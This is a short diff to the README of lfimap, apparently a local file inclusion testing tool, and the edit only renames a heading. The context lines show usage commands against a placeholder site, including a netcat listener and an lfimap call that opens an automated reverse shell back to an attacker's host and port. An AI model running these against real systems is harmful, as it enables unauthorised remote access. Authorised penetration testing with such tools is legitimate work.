@@ -104,6 +104,6 @@ POST mode: `sudo python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -a`
 ### Specify different testing parameter value
 `python3 lfimap.py "http://site.com/page.php?vuln=TEST" --param=TEST`
 
-### Reverse shell attack (Automated shell attack using available program on the target system (bash/nc/php/perl/telnet/powershell)
+### Automated reverse shell attack (using available program on the target system (bash/nc/php/perl/telnet/powershell)
 `sudo nc -nvlp PORT` <br>
 `sudo python3 lfimap.py "http://site.com/page.php?vuln=PWN" -a --lhost IP --lport PORT -x`
